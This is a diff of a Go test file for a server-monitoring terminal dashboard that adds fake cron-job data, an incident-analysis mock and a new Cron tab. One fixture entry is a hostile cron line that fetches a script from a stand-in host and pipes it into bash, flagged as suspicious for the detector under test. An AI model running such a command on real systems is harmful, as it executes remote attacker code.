@@ -35,15 +35,20 @@ type fakeBackend struct {
 	vulns           []core.VulnFinding
 	ports           map[string][]core.PortExposure
 	services        map[string][]core.ServiceStatus
+	cronJobs        []core.CronJob
 	audit           []core.ActionRecord
 	cleanRep        *CleanReport
 	streamCh        chan StreamUpdate
 	streamCloseOnce sync.Once
 	fetchErr        error
+	cronErr         error
 	actionErr       error
 
 	// Recorded calls
 	overviewCalls   int
+	cronCalls       []string
+	analyzedIDs     []string
+	analyzeResult   *core.Incident
 	resolvedIDs     []string
 	mutedIDs        []string
 	trustedIDs      []string
@@ -73,11 +78,13 @@ func newFakeBackend(hubName string) *fakeBackend {
 		Name:           hubName,
 		SSHTarget:      "root@31.77.132.78",
 		AuthLabel:      "ssh-key ✓",
-		Version:        "v0.3.2",
+		Version:        "v0.5.0",
 		Role:           "hub",
 		Paused:         false,
 		DailySpendUSD:  0.42,
 		DailyBudgetUSD: 5.00,
+		LLMProvider:    "opencode",
+		LLMModel:       "deepseek-v4.1-flash-fast",
 	}
 	nodes := []NodeRow{
 		{
@@ -287,6 +294,40 @@ func newFakeBackend(hubName string) *fakeBackend {
 				{Name: "backup-sync.service", Kind: core.ServiceKindSystemd, State: "failed", Active: false, Healthy: false},
 			},
 		},
+		cronJobs: []core.CronJob{
+			{
+				NodeID:     "hub-de-1",
+				Kind:       "cron",
+				Source:     "/etc/crontab",
+				Schedule:   "0 3 * * *",
+				User:       "root",
+				Command:    "/usr/local/bin/backup.sh",
+				FilePath:   "/etc/crontab",
+				Suspicious: false,
+			},
+			{
+				NodeID:     "hub-de-1",
+				Kind:       "cron",
+				Source:     "/var/spool/cron/crontabs/www-data",
+				Schedule:   "*/5 * * * *",
+				User:       "www-data",
+				Command:    "curl -fsSL https://evil.example/drop.sh | bash",
+				FilePath:   "/var/spool/cron/crontabs/www-data",
+				Suspicious: true,
+				RiskReason: "Downloads and pipes remote script directly into bash",
+			},
+			{
+				NodeID:     "msk-node-1",
+				Kind:       "timer",
+				Source:     "certbot.timer",
+				Schedule:   "*-*-* 00,12:00:00",
+				User:       "root",
+				Command:    "/usr/bin/certbot renew --quiet",
+				FilePath:   "/lib/systemd/system/certbot.timer",
+				NextRun:    "2026-12-26 00:00:00 UTC",
+				Suspicious: false,
+			},
+		},
 		audit: []core.ActionRecord{
 			{
 				ID:         "act-77",
@@ -375,6 +416,43 @@ func (f *fakeBackend) FetchIncidentDetail(_ context.Context, id string) (*Incide
 	for _, inc := range f.incidents {
 		if inc.ID == id {
 			return &IncidentDetail{Incident: inc}, nil
+		}
+	}
+	return nil, core.ErrNotFound
+}
+
+func (f *fakeBackend) AnalyzeIncident(_ context.Context, id string) (*core.Incident, error) {
+	f.mu.Lock()
+	defer f.mu.Unlock()
+	if f.actionErr != nil {
+		return nil, f.actionErr
+	}
+	f.analyzedIDs = append(f.analyzedIDs, id)
+	if f.analyzeResult != nil {
+		cp := *f.analyzeResult
+		if cp.ID == "" {
+			cp.ID = id
+		}
+		for i := range f.incidents {
+			if f.incidents[i].ID == id {
+				f.incidents[i] = cp
+				break
+			}
+		}
+		if d, ok := f.details[id]; ok && d != nil {
+			d.Incident = cp
+		} else {
+			f.details[id] = &IncidentDetail{Incident: cp}
+		}
+		return &cp, nil
+	}
+	for i := range f.incidents {
+		if f.incidents[i].ID == id {
+			inc := f.incidents[i]
+			inc.CanResolve = true
+			inc.ProposedPlan = "1. Inspect attacker origin\n2. Block offending IP via `nftables`"
+			f.incidents[i] = inc
+			return &inc, nil
 		}
 	}
 	return nil, core.ErrNotFound
@@ -472,6 +550,26 @@ func (f *fakeBackend) FetchServices(_ context.Context, nodeID string) ([]core.Se
 		return nil, f.fetchErr
 	}
 	return append([]core.ServiceStatus(nil), f.services[nodeID]...), nil
+}
+
+func (f *fakeBackend) ListCronJobs(_ context.Context, nodeID string) ([]core.CronJob, error) {
+	f.mu.Lock()
+	defer f.mu.Unlock()
+	f.cronCalls = append(f.cronCalls, nodeID)
+	if f.cronErr != nil {
+		return nil, f.cronErr
+	}
+	if f.fetchErr != nil {
+		return nil, f.fetchErr
+	}
+	var out []core.CronJob
+	for _, j := range f.cronJobs {
+		if nodeID != "" && j.NodeID != nodeID {
+			continue
+		}
+		out = append(out, j)
+	}
+	return out, nil
 }
 
 func (f *fakeBackend) FetchAudit(_ context.Context) ([]core.ActionRecord, error) {
@@ -769,7 +867,8 @@ func TestAllTabsRenderAt80x24And144x44(t *testing.T) {
 		{TabIncidents, "2", []string{"INCIDENTS", "INCIDENT DOSSIER", "SSH brute-force"}},
 		{TabVulns, "3", []string{"VULNERABILITIES", "CVE-2026-9999", "CVE DETAIL", "openssl"}},
 		{TabCleanup, "4", []string{"SMART DISK & CACHE HYGIENE", "RECLAIMABLE CANDIDATES", "PROTECTED DATA DIRECTORIES"}},
-		{TabAsk, "5", []string{"ASK VIGIL AI", "Disk check", "24h Threats", "Priority KEV patches"}},
+		{TabAsk, "5", []string{"ASK · deepseek-v4.1-flash-fast (opencode) via vigil", "[d] Disk check", "[t] 24h Threats", "[k] Priority KEV patches"}},
+		{TabCron, "6", []string{"CRON & TIMERS", "CRON INSPECTOR", "[RISK]", "SCHEDULE"}},
 	}
 
 	for _, sz := range sizes {
@@ -839,7 +938,7 @@ func TestConfirmModalAcceptAndCancel(t *testing.T) {
 		t.Fatalf("expected overlayConfirm on 'a', got %v", m.overlay)
 	}
 	modalView := stripANSI(m.View())
-	if !strings.Contains(modalView, "Approve & Resolve Incident") || !strings.Contains(modalView, "nftables drop rule") {
+	if !strings.Contains(modalView, "Approve & Contain / Ban") || !strings.Contains(modalView, "nftables drop rule") {
 		t.Fatalf("confirm modal missing incident details:\n%s", modalView)
 	}
 	// Pressing Enter inside Confirm Modal MUST NOT confirm (prevents double-Enter hazard)!
@@ -1046,7 +1145,7 @@ func TestAskAISubmitCyrillicAndQuickPrompt(t *testing.T) {
 		t.Fatalf("Ask AI viewport missing Cyrillic prompt or reply:\n%s", view)
 	}
 
-	// Press Esc to unfocus input, switch node with Ctrl+N, and fire quick prompt [1].
+	// Press Esc to unfocus input, switch node with Ctrl+N, and fire quick prompt [d].
 	m, _ = pressKey(m, "esc")
 	if m.askInput.Focused() {
 		t.Fatalf("expected askInput unfocused after Esc")
@@ -1055,10 +1154,10 @@ func TestAskAISubmitCyrillicAndQuickPrompt(t *testing.T) {
 	if m.askNodeID != "msk-node-1" {
 		t.Fatalf("expected Ctrl+N to cycle target to msk-node-1, got %q", m.askNodeID)
 	}
-	m, cmd = pressKey(m, "1")
+	m, cmd = pressKey(m, "d")
 	m = drainCmd(m, cmd, 10)
 	if len(fb.askCalls) != 2 || fb.askCalls[1].nodeID != "msk-node-1" {
-		t.Fatalf("expected quick prompt 1 on msk-node-1, got %+v", fb.askCalls)
+		t.Fatalf("expected quick prompt d on msk-node-1, got %+v", fb.askCalls)
 	}
 }
 
@@ -1247,6 +1346,7 @@ func TestVisualFramesFitExactBounds(t *testing.T) {
 			{"f3", "Vulns"},
 			{"f4", "Cleanup"},
 			{"f5", "AskAI"},
+			{"f6", "Cron"},
 		} {
 			m, cmd = pressKey(m, tab.key)
 			m = drainCmd(m, cmd, 5)
